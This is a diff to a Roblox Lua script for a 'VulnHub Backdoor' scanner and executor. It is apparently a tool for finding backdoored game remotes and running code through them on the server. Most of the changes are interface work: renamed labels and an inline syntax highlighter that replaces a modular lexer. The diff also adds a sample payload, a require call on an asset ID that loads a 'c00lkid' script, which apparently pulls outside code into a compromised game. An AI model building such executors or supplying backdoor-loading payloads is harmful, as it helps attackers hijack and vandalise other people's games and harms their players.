@@ -91,7 +91,7 @@ statusLabel.Size = UDim2.new(1, -50, 0, 26)
 statusLabel.Position = UDim2.new(0, 10, 0, 38)
 statusLabel.BackgroundColor3 = Color3.fromRGB(32, 32, 40)
 statusLabel.BorderSizePixel = 0
-statusLabel.Text = "Deep remote scanner ready (Press LeftAlt to toggle UI)"
+statusLabel.Text = "Remote scanner ready (Press LeftAlt to toggle UI)"
 statusLabel.TextColor3 = Color3.fromRGB(235, 235, 240)
 statusLabel.Font = Enum.Font.GothamBold
 statusLabel.TextSize = 10
@@ -157,7 +157,7 @@ G2L["1a"].Size = UDim2.new(1, -20, 0, 38)
 G2L["1a"].Position = UDim2.new(0, 10, 0, 104)
 G2L["1a"].BackgroundColor3 = Color3.fromRGB(0, 160, 110)
 G2L["1a"].BorderSizePixel = 0
-G2L["1a"].Text = "Start Deep Scan"
+G2L["1a"].Text = "Start Scan"
 G2L["1a"].TextColor3 = Color3.fromRGB(255, 255, 255)
 G2L["1a"].Font = Enum.Font.GothamBold
 G2L["1a"].TextSize = 13
@@ -170,7 +170,7 @@ devFooterLabel.Size = UDim2.new(1, -20, 0, 24)
 devFooterLabel.Position = UDim2.new(0, 10, 0, 150)
 devFooterLabel.BackgroundColor3 = Color3.fromRGB(28, 28, 36)
 devFooterLabel.BorderSizePixel = 0
-devFooterLabel.Text = "VulnHub Backdoor | Deep Scanner & Executor"
+devFooterLabel.Text = "VulnHub Backdoor | Scanner & Executor"
 devFooterLabel.TextColor3 = Color3.fromRGB(0, 255, 200)
 devFooterLabel.Font = Enum.Font.GothamBold
 devFooterLabel.TextSize = 10
@@ -194,14 +194,45 @@ local boxStroke = Instance.new("UIStroke", G2L["f"])
 boxStroke.Color = Color3.fromRGB(0, 180, 255)
 boxStroke.Thickness = 1
 
+local editorScroll = Instance.new("ScrollingFrame")
+editorScroll.Name = "EditorScroll"
+editorScroll.Size = UDim2.new(1, -12, 1, -10)
+editorScroll.Position = UDim2.new(0, 6, 0, 5)
+editorScroll.BackgroundTransparency = 1
+editorScroll.BorderSizePixel = 0
+editorScroll.ScrollBarThickness = 4
+editorScroll.ScrollBarImageColor3 = Color3.fromRGB(0, 180, 255)
+editorScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+editorScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
+editorScroll.Parent = G2L["f"]
+
+local highlightLabel = Instance.new("TextLabel")
+highlightLabel.Name = "SyntaxHighlight"
+highlightLabel.Size = UDim2.new(1, -8, 0, 0)
+highlightLabel.AutomaticSize = Enum.AutomaticSize.Y
+highlightLabel.Position = UDim2.new(0, 0, 0, 0)
+highlightLabel.BackgroundTransparency = 1
+highlightLabel.RichText = true
+highlightLabel.Text = ""
+highlightLabel.TextColor3 = Color3.fromRGB(235, 235, 240)
+highlightLabel.Font = Enum.Font.Code
+highlightLabel.TextSize = 13
+highlightLabel.TextXAlignment = Enum.TextXAlignment.Left
+highlightLabel.TextYAlignment = Enum.TextYAlignment.Top
+highlightLabel.TextWrapped = true
+highlightLabel.ZIndex = 2
+highlightLabel.Parent = editorScroll
+
 G2L["11"] = Instance.new("TextBox")
 G2L["11"].Name = "TextBox"
-G2L["11"].Size = UDim2.new(1, -12, 1, -10)
-G2L["11"].Position = UDim2.new(0, 6, 0, 5)
+G2L["11"].Size = UDim2.new(1, -8, 1, 0)
+G2L["11"].Position = UDim2.new(0, 0, 0, 0)
 G2L["11"].BackgroundTransparency = 1
 G2L["11"].Text = ""
 G2L["11"].PlaceholderText = 'print("VulnHub Hub Loaded!")'
+G2L["11"].PlaceholderColor3 = Color3.fromRGB(115, 122, 138)
 G2L["11"].TextColor3 = Color3.fromRGB(235, 235, 240)
+G2L["11"].TextTransparency = 1
 G2L["11"].Font = Enum.Font.Code
 G2L["11"].TextSize = 13
 G2L["11"].TextXAlignment = Enum.TextXAlignment.Left
@@ -209,23 +240,277 @@ G2L["11"].TextYAlignment = Enum.TextYAlignment.Top
 G2L["11"].TextWrapped = true
 G2L["11"].MultiLine = true
 G2L["11"].ClearTextOnFocus = false
-G2L["11"].Parent = G2L["f"]
+G2L["11"].ZIndex = 3
+G2L["11"].Parent = editorScroll
 
-G2L["12"] = Instance.new("LocalScript")
-G2L["12"].Name = "Highlight"
-G2L["12"].Parent = G2L["11"]
+local EXAMPLE_CODE = 'require(79802892692544).load("c00lkid")'
+local usingExample = true
 
-G2L["13"] = Instance.new("ModuleScript")
-G2L["13"].Name = "Highlighter"
-G2L["13"].Parent = G2L["12"]
+local LUA_KEYWORDS = {
+	["and"] = true, ["break"] = true, ["continue"] = true, ["do"] = true,
+	["else"] = true, ["elseif"] = true, ["end"] = true, ["export"] = true,
+	["false"] = true, ["for"] = true, ["function"] = true, ["if"] = true,
+	["in"] = true, ["local"] = true, ["nil"] = true, ["not"] = true,
+	["or"] = true, ["repeat"] = true, ["return"] = true, ["then"] = true,
+	["true"] = true, ["type"] = true, ["typeof"] = true, ["until"] = true,
+	["while"] = true,
+}
 
-G2L["14"] = Instance.new("ModuleScript")
-G2L["14"].Name = "lexer"
-G2L["14"].Parent = G2L["13"]
+local LUA_BUILTINS = {
+	["game"] = true, ["workspace"] = true, ["script"] = true, ["shared"] = true,
+	["task"] = true, ["coroutine"] = true, ["debug"] = true, ["math"] = true,
+	["string"] = true, ["table"] = true, ["bit32"] = true, ["utf8"] = true,
+	["os"] = true, ["buffer"] = true, ["vector"] = true, ["Instance"] = true,
+	["Vector2"] = true, ["Vector3"] = true, ["CFrame"] = true, ["UDim"] = true,
+	["UDim2"] = true, ["Color3"] = true, ["BrickColor"] = true, ["Enum"] = true,
+	["TweenInfo"] = true, ["Ray"] = true, ["RaycastParams"] = true, ["NumberRange"] = true,
+	["NumberSequence"] = true, ["ColorSequence"] = true, ["Rect"] = true, ["Region3"] = true,
+	["print"] = true, ["warn"] = true, ["error"] = true, ["assert"] = true,
+	["pcall"] = true, ["xpcall"] = true, ["pairs"] = true, ["ipairs"] = true,
+	["next"] = true, ["select"] = true, ["unpack"] = true, ["tonumber"] = true,
+	["tostring"] = true, ["setmetatable"] = true, ["getmetatable"] = true,
+	["rawget"] = true, ["rawset"] = true, ["rawequal"] = true, ["rawlen"] = true,
+	["require"] = true, ["delay"] = true, ["elapsedTime"] = true, ["gcinfo"] = true,
+	["tick"] = true, ["time"] = true, ["wait"] = true, ["spawn"] = true,
+	["getfenv"] = true, ["setfenv"] = true, ["newproxy"] = true,
+}
 
-G2L["15"] = Instance.new("ModuleScript")
-G2L["15"].Name = "language"
-G2L["15"].Parent = G2L["14"]
+local LUA_OPERATORS = {
+	["+"] = true, ["-"] = true, ["*"] = true, ["/"] = true, ["//"] = true,
+	["%"] = true, ["^"] = true, ["#"] = true, ["=="] = true, ["~="] = true,
+	["<="] = true, [">="] = true, ["<"] = true, [">"] = true, ["="] = true,
+	["+="] = true, ["-="] = true, ["*="] = true, ["/="] = true, ["//="] = true,
+	["%="] = true, ["^="] = true, [".."] = true, ["..="] = true, ["..."] = true,
+	["::"] = true, ["->"] = true,
+}
+
+local function escapeXml(text: string): string
+	text = string.gsub(text, "&", "&amp;")
+	text = string.gsub(text, "<", "&lt;")
+	text = string.gsub(text, ">", "&gt;")
+	text = string.gsub(text, "\"", "&quot;")
+	return text
+end
+
+local function wrapColor(token: string, hex: string): string
+	return '<font color="' .. hex .. '">' .. escapeXml(token) .. "</font>"
+end
+
+local function matchLongBracketClose(source: string, startPos: number, eqCount: number): number?
+	local len = #source
+	local i = startPos
+	while i <= len - 1 - eqCount do
+		if string.sub(source, i, i) == "]" then
+			local eq = 0
+			while i + 1 + eq <= len and string.sub(source, i + 1 + eq, i + 1 + eq) == "=" do
+				eq += 1
+			end
+			if eq == eqCount and i + 1 + eq <= len and string.sub(source, i + 1 + eq, i + 1 + eq) == "]" then
+				return i + 1 + eq
+			end
+		end
+		i += 1
+	end
+	return nil
+end
+
+local function highlightLua(source: string): string
+	local parts = {}
+	local i, len = 1, #source
+
+	while i <= len do
+		local ch = string.sub(source, i, i)
+
+		if string.sub(source, i, i + 1) == "--" then
+			local afterDash = i + 2
+			local eqMatch = string.match(string.sub(source, afterDash), "^%[(=*)%[")
+			if eqMatch ~= nil then
+				local eqCount = #eqMatch
+				local openLen = 2 + eqCount
+				local closePos = matchLongBracketClose(source, i + openLen, eqCount)
+				local stop = closePos or len
+				table.insert(parts, wrapColor(string.sub(source, i, stop), "#6A9955"))
+				i = stop + 1
+			else
+				local nl = string.find(source, "\n", afterDash, true)
+				local stop = nl and (nl - 1) or len
+				table.insert(parts, wrapColor(string.sub(source, i, stop), "#6A9955"))
+				i = stop + 1
+			end
+		elseif ch == "[" then
+			local eqMatch = string.match(string.sub(source, i), "^%[(=*)%[")
+			if eqMatch ~= nil then
+				local eqCount = #eqMatch
+				local closePos = matchLongBracketClose(source, i + 2 + eqCount, eqCount)
+				local stop = closePos or len
+				table.insert(parts, wrapColor(string.sub(source, i, stop), "#CE9178"))
+				i = stop + 1
+			else
+				table.insert(parts, wrapColor(ch, "#D4D4D4"))
+				i += 1
+			end
+		elseif ch == "`" then
+			local j = i + 1
+			while j <= len do
+				local c = string.sub(source, j, j)
+				if c == "\\" then
+					j += 2
+				elseif c == "`" then
+					j += 1
+					break
+				else
+					j += 1
+				end
+			end
+			table.insert(parts, wrapColor(string.sub(source, i, j - 1), "#CE9178"))
+			i = j
+		elseif ch == '"' or ch == "'" then
+			local quote = ch
+			local j = i + 1
+			local out = { quote }
+			while j <= len do
+				local c = string.sub(source, j, j)
+				if c == "\\" then
+					local escEnd = math.min(len, j + 1)
+					table.insert(out, wrapColor(string.sub(source, j, escEnd), "#D7BA7D"))
+					j = escEnd + 1
+				elseif c == quote then
+					table.insert(out, quote)
+					j += 1
+					break
+				else
+					table.insert(out, escapeXml(c))
+					j += 1
+				end
+			end
+			table.insert(parts, '<font color="#CE9178">' .. table.concat(out) .. "</font>")
+			i = j
+		elseif string.match(ch, "[%a_]") then
+			local j = i + 1
+			while j <= len and string.match(string.sub(source, j, j), "[%w_]") do
+				j += 1
+			end
+			local word = string.sub(source, i, j - 1)
+
+			local prevChar = (i > 1) and string.sub(source, i - 1, i - 1) or ""
+			local k = j
+			while k <= len and string.match(string.sub(source, k, k), "%s") do
+				k += 1
+			end
+			local nextChar = (k <= len) and string.sub(source, k, k) or ""
+
+			if LUA_KEYWORDS[word] then
+				table.insert(parts, wrapColor(word, "#569CD6"))
+			elseif prevChar == ":" and (nextChar == "(" or nextChar == '"' or nextChar == "'" or nextChar == "{") then
+				table.insert(parts, wrapColor(word, "#DCDCAA"))
+			elseif nextChar == "(" then
+				if LUA_BUILTINS[word] then
+					table.insert(parts, wrapColor(word, "#4EC9B0"))
+				else
+					table.insert(parts, wrapColor(word, "#DCDCAA"))
+				end
+			elseif LUA_BUILTINS[word] then
+				table.insert(parts, wrapColor(word, "#4EC9B0"))
+			elseif prevChar == "." then
+				table.insert(parts, wrapColor(word, "#9CDCFE"))
+			else
+				table.insert(parts, wrapColor(word, "#E6EDF3"))
+			end
+			i = j
+		elseif string.match(ch, "%d") or (ch == "." and i < len and string.match(string.sub(source, i + 1, i + 1), "%d")) then
+			local j = i + 1
+			if ch == "0" and i < len then
+				local base = string.sub(source, i + 1, i + 1)
+				if base == "x" or base == "X" then
+					j = i + 2
+					while j <= len and string.match(string.sub(source, j, j), "[%x_]") do
+						j += 1
+					end
+				elseif base == "b" or base == "B" then
+					j = i + 2
+					while j <= len and string.match(string.sub(source, j, j), "[01_]") do
+						j += 1
+					end
+				end
+			end
+			while j <= len and string.match(string.sub(source, j, j), "[%w_%.]") do
+				local c = string.sub(source, j, j)
+				if (c == "+" or c == "-") and j > 1 and string.match(string.sub(source, j - 1, j - 1), "[eEpP]") then
+					j += 1
+				elseif string.match(c, "[%w_%.]") then
+					j += 1
+				else
+					break
+				end
+			end
+			table.insert(parts, wrapColor(string.sub(source, i, j - 1), "#B5CEA8"))
+			i = j
+		else
+			local matchedOp = nil
+			for _, opLen in ipairs({ 3, 2, 1 }) do
+				if i + opLen - 1 <= len then
+					local candidate = string.sub(source, i, i + opLen - 1)
+					if LUA_OPERATORS[candidate] then
+						matchedOp = candidate
+						break
+					end
+				end
+			end
+
+			if matchedOp then
+				table.insert(parts, wrapColor(matchedOp, "#D4D4D4"))
+				i += #matchedOp
+			elseif ch == "(" or ch == ")" or ch == "[" or ch == "]" or ch == "{" or ch == "}" then
+				table.insert(parts, wrapColor(ch, "#FFD700"))
+				i += 1
+			else
+				table.insert(parts, escapeXml(ch))
+				i += 1
+			end
+		end
+	end
+
+	return table.concat(parts)
+end
+
+local function syncSyntaxHighlight()
+	if usingExample then
+		highlightLabel.Text = '<font color="#737A8A">' .. escapeXml(EXAMPLE_CODE) .. "</font>"
+	else
+		highlightLabel.Text = highlightLua(G2L["11"].Text)
+	end
+	local minHeight = editorScroll.AbsoluteSize.Y
+	local contentHeight = math.max(minHeight, highlightLabel.TextBounds.Y + 8)
+	G2L["11"].Size = UDim2.new(1, -8, 0, contentHeight)
+end
+
+local function restoreExampleIfEmpty()
+	if G2L["11"].Text == "" then
+		usingExample = true
+		syncSyntaxHighlight()
+	end
+end
+
+G2L["11"].Focused:Connect(function()
+	if usingExample then
+		usingExample = false
+		G2L["11"].Text = ""
+		syncSyntaxHighlight()
+	end
+end)
+
+G2L["11"].FocusLost:Connect(function()
+	restoreExampleIfEmpty()
+end)
+
+G2L["11"]:GetPropertyChangedSignal("Text"):Connect(function()
+	if G2L["11"].Text ~= "" then
+		usingExample = false
+	end
+	syncSyntaxHighlight()
+end)
+editorScroll:GetPropertyChangedSignal("AbsoluteSize"):Connect(syncSyntaxHighlight)
+restoreExampleIfEmpty()
 
 G2L["7"] = Instance.new("Frame")
 G2L["7"].Name = "Execute"
@@ -245,6 +530,7 @@ G2L["8"].Text = "Execute"
 G2L["8"].TextColor3 = Color3.fromRGB(255, 255, 255)
 G2L["8"].Font = Enum.Font.GothamBold
 G2L["8"].TextSize = 12
+G2L["8"].Parent = G2L["7"]
 
 G2L["b"] = Instance.new("Frame")
 G2L["b"].Name = "Clear"
@@ -267,613 +553,7 @@ G2L["c"].Text = "Clear"
 G2L["c"].TextColor3 = Color3.fromRGB(0, 255, 200)
 G2L["c"].Font = Enum.Font.GothamBold
 G2L["c"].TextSize = 12
-
-local G2L_MODULES = {}
-local function require(Module: ModuleScript)
-	local ModuleState = G2L_MODULES[Module]
-	if ModuleState then
-		if not ModuleState.Required then
-			ModuleState.Required = true
-			ModuleState.Value = ModuleState.Closure()
-		end
-		return ModuleState.Value
-	end
-	return getfenv().require(Module)
-end
-
-G2L_MODULES[G2L["13"]] = {
-	Closure = function()
-		local script = G2L["13"]
-		local function SanitizeRichText(s: string): string
-			return string.gsub(
-				string.gsub(string.gsub(string.gsub(string.gsub(s, "&", "&amp;"), "<", "&lt;"), ">", "&gt;"), '"', "&quot;"),
-				"'",
-				"&apos;"
-			)
-		end
-		local function SanitizeTabs(s: string): string
-			return string.gsub(s, "\t", " ")
-		end
-		local function SanitizeControl(s: string): string
-			return string.gsub(s, "[\0\1\2\3\4\5\6\7\8\11\12\13\14\15\16\17\18\19\20\21\22\23\24\25\26\27\28\29\30\31]+", "")
-		end
-		local TokenColors = {
-			["background"] = Color3.fromRGB(28, 28, 36),
-			["iden"] = Color3.fromRGB(234, 234, 234),
-			["keyword"] = Color3.fromRGB(215, 174, 255),
-			["builtin"] = Color3.fromRGB(131, 206, 255),
-			["string"] = Color3.fromRGB(196, 255, 193),
-			["number"] = Color3.fromRGB(255, 125, 125),
-			["comment"] = Color3.fromRGB(140, 140, 155),
-			["operator"] = Color3.fromRGB(255, 239, 148),
-			["custom"] = Color3.fromRGB(0, 255, 200),
-		}
-		local ColorFormatter = {}
-		local LastData = {}
-		local Cleanups = {}
-		local Highlighter = {
-			defaultLexer = require(script.lexer),
-		}
-		function Highlighter.highlight(props)
-			local textObject = props.textObject
-			local src = SanitizeTabs(SanitizeControl(props.src or textObject.Text))
-			local lexer = props.lexer or Highlighter.defaultLexer
-			local customLang = props.customLang
-			local forceUpdate = props.forceUpdate
-			local data = LastData[textObject]
-			if data == nil then
-				data = {
-					Text = "",
-					Labels = {},
-					Lines = {},
-					Lexer = lexer,
-					CustomLang = customLang,
-				}
-				LastData[textObject] = data
-			elseif forceUpdate ~= true and data.Text == src then
-				return
-			end
-			local lineLabels = data.Labels
-			local previousLines = data.Lines
-			local lines = string.split(src, "\n")
-			data.Lines = lines
-			data.Text = src
-			data.Lexer = lexer
-			data.CustomLang = customLang
-			textObject.RichText = false
-			textObject.Text = src
-			textObject.TextXAlignment = Enum.TextXAlignment.Left
-			textObject.TextYAlignment = Enum.TextYAlignment.Top
-			textObject.BackgroundColor3 = TokenColors.background
-			textObject.TextColor3 = TokenColors.iden
-			textObject.TextTransparency = 0.5
-			local lineFolder = textObject:FindFirstChild("SyntaxHighlights")
-			if lineFolder == nil then
-				local newLineFolder = Instance.new("Folder")
-				newLineFolder.Name = "SyntaxHighlights"
-				newLineFolder.Parent = textObject
-				lineFolder = newLineFolder
-			end
-			local cleanup = Cleanups[textObject]
-			if not cleanup then
-				local connections = {}
-				local function newCleanup()
-					for _, label in ipairs(lineLabels) do
-						label:Destroy()
-					end
-					table.clear(lineLabels)
-					lineLabels = nil
-					LastData[textObject] = nil
-					Cleanups[textObject] = nil
-					for _, connection in connections do
-						connection:Disconnect()
-					end
-					table.clear(connections)
-					connections = nil
-				end
-				Cleanups[textObject] = newCleanup
-				cleanup = newCleanup
-				table.insert(connections, textObject.AncestryChanged:Connect(function()
-					if textObject.Parent then
-						return
-					end
-					cleanup()
-				end))
-				table.insert(connections, textObject:GetPropertyChangedSignal("TextBounds"):Connect(function()
-					Highlighter.highlight({
-						textObject = textObject,
-						forceUpdate = true,
-						lexer = lexer,
-						customLang = customLang,
-					})
-				end))
-				table.insert(connections, textObject:GetPropertyChangedSignal("Text"):Connect(function()
-					Highlighter.highlight({
-						textObject = textObject,
-						lexer = lexer,
-						customLang = customLang,
-					})
-				end))
-				table.insert(connections, textObject:GetPropertyChangedSignal("AbsoluteSize"):Connect(function()
-					Highlighter.highlight({
-						textObject = textObject,
-						forceUpdate = true,
-						lexer = lexer,
-						customLang = customLang,
-					})
-				end))
-			end
-			if src == "" then
-				for l = 1, #lineLabels do
-					if lineLabels[l].Text == "" then continue end
-					lineLabels[l].Text = ""
-				end
-				return cleanup
-			end
-			local textBounds = textObject.TextBounds
-			while (textBounds.Y ~= textBounds.Y) or (textBounds.Y < 1) do
-				task.wait()
-				textBounds = textObject.TextBounds
-			end
-			if LastData[textObject] == nil then
-				return cleanup
-			end
-			local numLines = #lines
-			local textHeight = textBounds.Y / numLines * textObject.LineHeight
-			local richText, index, lineNumber = table.create(5), 0, 1
-			for token: string, content: string in lexer.scan(src) do
-				local Color =
-					if customLang and customLang[content] then
-						TokenColors["custom"]
-					else
-						TokenColors[token] or TokenColors["iden"]
-				local tokenLines = string.split(SanitizeRichText(content), "\n")
-				for l, line in ipairs(tokenLines) do
-					local lineLabel = lineLabels[lineNumber]
-					if not lineLabel then
-						local newLabel = Instance.new("TextLabel")
-						newLabel.Name = "Line_" .. lineNumber
-						newLabel.RichText = true
-						newLabel.BackgroundTransparency = 1
-						newLabel.Text = ""
-						newLabel.TextXAlignment = Enum.TextXAlignment.Left
-						newLabel.TextYAlignment = Enum.TextYAlignment.Top
-						newLabel.Parent = lineFolder
-						newLabel.TextWrapped = true
-						lineLabels[lineNumber] = newLabel
-						lineLabel = newLabel
-					end
-					lineLabel.TextColor3 = TokenColors["iden"]
-					lineLabel.Font = textObject.Font
-					lineLabel.TextSize = textObject.TextSize
-					lineLabel.Size = UDim2.new(1, 0, 0, math.ceil(textHeight))
-					lineLabel.Position = UDim2.fromScale(0, textHeight * (lineNumber - 1) / textObject.AbsoluteSize.Y)
-					if l > 1 then
-						if forceUpdate or lines[lineNumber] ~= previousLines[lineNumber] then
-							lineLabels[lineNumber].Text = table.concat(richText)
-						end
-						lineNumber += 1
-						index = 0
-						table.clear(richText)
-					end
-					if forceUpdate or lines[lineNumber] ~= previousLines[lineNumber] then
-						index += 1
-						if Color ~= TokenColors["iden"] and string.find(line, "[%S%C]") then
-							richText[index] = string.format(ColorFormatter[Color], line)
-						else
-							richText[index] = line
-						end
-					end
-				end
-			end
-			if richText[1] and lineLabels[lineNumber] then
-				lineLabels[lineNumber].Text = table.concat(richText)
-			end
-			for l = lineNumber + 1, #lineLabels do
-				if lineLabels[l].Text == "" then continue end
-				lineLabels[l].Text = ""
-			end
-			return cleanup
-		end
-		function Highlighter.refresh()
-			for textObject, data in pairs(LastData) do
-				for _, lineLabel in ipairs(data.Labels) do
-					lineLabel.TextColor3 = TokenColors["iden"]
-				end
-				Highlighter.highlight({
-					textObject = textObject,
-					forceUpdate = true,
-					src = data.Text,
-					lexer = data.Lexer,
-					customLang = data.CustomLang,
-				})
-			end
-		end
-		function Highlighter.setTokenColors(colors)
-			for token, color in colors do
-				TokenColors[token] = color
-				ColorFormatter[color] = string.format(
-					'<font color="#%.2x%.2x%.2x">',
-					color.R * 255,
-					color.G * 255,
-					color.B * 255
-				) .. "%s</font>"
-			end
-			Highlighter.refresh()
-		end
-		Highlighter.setTokenColors(TokenColors)
-		return Highlighter
-	end,
-}
-
-G2L_MODULES[G2L["14"]] = {
-	Closure = function()
-		local script = G2L["14"]
-		local lexer = {}
-		local Prefix, Suffix, Cleaner = "^[%c%s]*", "[%c%s]*", "[%c%s]+"
-		local UNICODE = "[%z\x01-\x7F\xC2-\xF4][\x80-\xBF]+"
-		local NUMBER_A = "0[xX][%da-fA-F_]+"
-		local NUMBER_B = "0[bB][01_]+"
-		local NUMBER_C = "%d+%.?%d*[eE][%+%-]?%d+"
-		local NUMBER_D = "%d+[%._]?[%d_eE]*"
-		local OPERATORS = "[:;<>/~%*%(%)%-={},%.#%^%+%%]+"
-		local BRACKETS = "[%[%]]+"
-		local IDEN = "[%a_][%w_]*"
-		local STRING_EMPTY = "(['\"])%1"
-		local STRING_PLAIN = "(['\"])[^\n]-([^\\]%1)"
-		local STRING_INTER = "`[^\n]-`"
-		local STRING_INCOMP_A = "(['\"]).-\n"
-		local STRING_INCOMP_B = "(['\"])[^\n]*"
-		local STRING_MULTI = "%[(=*)%[.-%]%1%]"
-		local STRING_MULTI_INCOMP = "%[=*%[.-.*"
-		local COMMENT_MULTI = "%-%-%[(=*)%[.-%]%1%]"
-		local COMMENT_MULTI_INCOMP = "%-%-%[=*%[.-.*"
-		local COMMENT_PLAIN = "%-%-.-\n"
-		local COMMENT_INCOMP = "%-%-.*"
-		local lang = require(script.language)
-		local lua_keyword = lang.keyword
-		local lua_builtin = lang.builtin
-		local lua_libraries = lang.libraries
-		lexer.language = lang
-		local lua_matches = {
-			{ Prefix .. IDEN .. Suffix, "var" },
-			{ Prefix .. NUMBER_A .. Suffix, "number" },
-			{ Prefix .. NUMBER_B .. Suffix, "number" },
-			{ Prefix .. NUMBER_C .. Suffix, "number" },
-			{ Prefix .. NUMBER_D .. Suffix, "number" },
-			{ Prefix .. STRING_EMPTY .. Suffix, "string" },
-			{ Prefix .. STRING_PLAIN .. Suffix, "string" },
-			{ Prefix .. STRING_INCOMP_A .. Suffix, "string" },
-			{ Prefix .. STRING_INCOMP_B .. Suffix, "string" },
-			{ Prefix .. STRING_MULTI .. Suffix, "string" },
-			{ Prefix .. STRING_MULTI_INCOMP .. Suffix, "string" },
-			{ Prefix .. STRING_INTER .. Suffix, "string_inter" },
-			{ Prefix .. COMMENT_MULTI .. Suffix, "comment" },
-			{ Prefix .. COMMENT_MULTI_INCOMP .. Suffix, "comment" },
-			{ Prefix .. COMMENT_PLAIN .. Suffix, "comment" },
-			{ Prefix .. COMMENT_INCOMP .. Suffix, "comment" },
-			{ Prefix .. OPERATORS .. Suffix, "operator" },
-			{ Prefix .. BRACKETS .. Suffix, "operator" },
-			{ Prefix .. UNICODE .. Suffix, "iden" },
-			{ "^.", "iden" },
-		}
-		local PATTERNS, TOKENS = {}, {}
-		for i, m in lua_matches do
-			PATTERNS[i] = m[1]
-			TOKENS[i] = m[2]
-		end
-		function lexer.scan(s: string)
-			local index = 1
-			local size = #s
-			local previousContent1, previousContent2, previousContent3, previousToken = "", "", "", ""
-			local thread = coroutine.create(function()
-				while index <= size do
-					local matched = false
-					for tokenType, pattern in ipairs(PATTERNS) do
-						local start, finish = string.find(s, pattern, index)
-						if start == nil then continue end
-						index = finish + 1
-						matched = true
-						local content = string.sub(s, start, finish)
-						local rawToken = TOKENS[tokenType]
-						local processedToken = rawToken
-						if rawToken == "var" then
-							local cleanContent = string.gsub(content, Cleaner, "")
-							if lua_keyword[cleanContent] then
-								processedToken = "keyword"
-							elseif lua_builtin[cleanContent] then
-								processedToken = "builtin"
-							elseif string.find(previousContent1, "%.[%s%c]*$") and previousToken ~= "comment" then
-								local parent = string.gsub(previousContent2, Cleaner, "")
-								local lib = lua_libraries[parent]
-								if lib and lib[cleanContent] and not string.find(previousContent3, "%.[%s%c]*$") then
-									processedToken = "builtin"
-								else
-									processedToken = "iden"
-								end
-							else
-								processedToken = "iden"
-							end
-						elseif rawToken == "string_inter" then
-							if not string.find(content, "[^\\]{") then
-								processedToken = "string"
-							else
-								processedToken = nil
-								local isString = true
-								local subIndex = 1
-								local subSize = #content
-								while subIndex <= subSize do
-									local subStart, subFinish = string.find(content, "^.-[^\\][{}]", subIndex)
-									if subStart == nil then
-										coroutine.yield("string", string.sub(content, subIndex))
-										break
-									end
-									if isString then
-										subIndex = subFinish + 1
-										coroutine.yield("string", string.sub(content, subStart, subFinish))
-										isString = false
-									else
-										subIndex = subFinish
-										local subContent = string.sub(content, subStart, subFinish - 1)
-										for innerToken, innerContent in lexer.scan(subContent) do
-											coroutine.yield(innerToken, innerContent)
-										end
-										isString = true
-									end
-								end
-							end
-						end
-						previousContent3 = previousContent2
-						previousContent2 = previousContent1
-						previousContent1 = content
-						previousToken = processedToken or rawToken
-						if processedToken then
-							coroutine.yield(processedToken, content)
-						end
-						break
-					end
-					if not matched then
-						return
-					end
-				end
-			end)
-			return function()
-				if coroutine.status(thread) == "dead" then
-					return
-				end
-				local success, token, content = coroutine.resume(thread)
-				if success and token then
-					return token, content
-				end
-			end
-		end
-		function lexer.navigator()
-			local nav = {
-				Source = "",
-				TokenCache = table.create(50),
-				_RealIndex = 0,
-				_UserIndex = 0,
-				_ScanThread = nil,
-			}
-			function nav:Destroy()
-				self.Source = nil
-				self._RealIndex = nil
-				self._UserIndex = nil
-				self.TokenCache = nil
-				self._ScanThread = nil
-			end
-			function nav:SetSource(SourceString)
-				self.Source = SourceString
-				self._RealIndex = 0
-				self._UserIndex = 0
-				table.clear(self.TokenCache)
-				self._ScanThread = coroutine.create(function()
-					for Token, Src in lexer.scan(self.Source) do
-						self._RealIndex += 1
-						self.TokenCache[self._RealIndex] = { Token, Src }
-						coroutine.yield(Token, Src)
-					end
-				end)
-			end
-			function nav.Next()
-				nav._UserIndex += 1
-				if nav._RealIndex >= nav._UserIndex then
-					return table.unpack(nav.TokenCache[nav._UserIndex])
-				elseif coroutine.status(nav._ScanThread) ~= "dead" then
-					local success, token, src = coroutine.resume(nav._ScanThread)
-					if success and token then
-						return token, src
-					end
-				end
-			end
-			function nav.Peek(PeekAmount)
-				local GoalIndex = nav._UserIndex + PeekAmount
-				if nav._RealIndex >= GoalIndex then
-					if GoalIndex > 0 then
-						return table.unpack(nav.TokenCache[GoalIndex])
-					end
-				elseif coroutine.status(nav._ScanThread) ~= "dead" then
-					local IterationsAway = GoalIndex - nav._RealIndex
-					local success, token, src = nil, nil, nil
-					for _ = 1, IterationsAway do
-						success, token, src = coroutine.resume(nav._ScanThread)
-						if not (success or token) then
-							break
-						end
-					end
-					return token, src
-				end
-			end
-			return nav
-		end
-		return lexer
-	end,
-}
-
-G2L_MODULES[G2L["15"]] = {
-	Closure = function()
-		local language = {
-			keyword = {
-				["and"] = "keyword", ["break"] = "keyword", ["continue"] = "keyword",
-				["do"] = "keyword", ["else"] = "keyword", ["elseif"] = "keyword",
-				["end"] = "keyword", ["export"] = "keyword", ["false"] = "keyword",
-				["for"] = "keyword", ["function"] = "keyword", ["if"] = "keyword",
-				["in"] = "keyword", ["local"] = "keyword", ["nil"] = "keyword",
-				["not"] = "keyword", ["or"] = "keyword", ["repeat"] = "keyword",
-				["return"] = "keyword", ["self"] = "keyword", ["then"] = "keyword",
-				["true"] = "keyword", ["type"] = "keyword", ["typeof"] = "keyword",
-				["until"] = "keyword", ["while"] = "keyword",
-			},
-			builtin = {
-				["assert"] = "function", ["error"] = "function", ["getfenv"] = "function",
-				["getmetatable"] = "function", ["ipairs"] = "function", ["loadstring"] = "function",
-				["newproxy"] = "function", ["next"] = "function", ["pairs"] = "function",
-				["pcall"] = "function", ["print"] = "function", ["rawequal"] = "function",
-				["rawget"] = "function", ["rawlen"] = "function", ["rawset"] = "function",
-				["select"] = "function", ["setfenv"] = "function", ["setmetatable"] = "function",
-				["tonumber"] = "function", ["tostring"] = "function", ["unpack"] = "function",
-				["xpcall"] = "function", ["collectgarbage"] = "function", ["_G"] = "table",
-				["_VERSION"] = "string", ["bit32"] = "table", ["coroutine"] = "table",
-				["debug"] = "table", ["math"] = "table", ["os"] = "table",
-				["string"] = "table", ["table"] = "table", ["utf8"] = "table",
-				["DebuggerManager"] = "function", ["delay"] = "function", ["gcinfo"] = "function",
-				["PluginManager"] = "function", ["require"] = "function", ["settings"] = "function",
-				["spawn"] = "function", ["tick"] = "function", ["time"] = "function",
-				["UserSettings"] = "function", ["wait"] = "function", ["warn"] = "function",
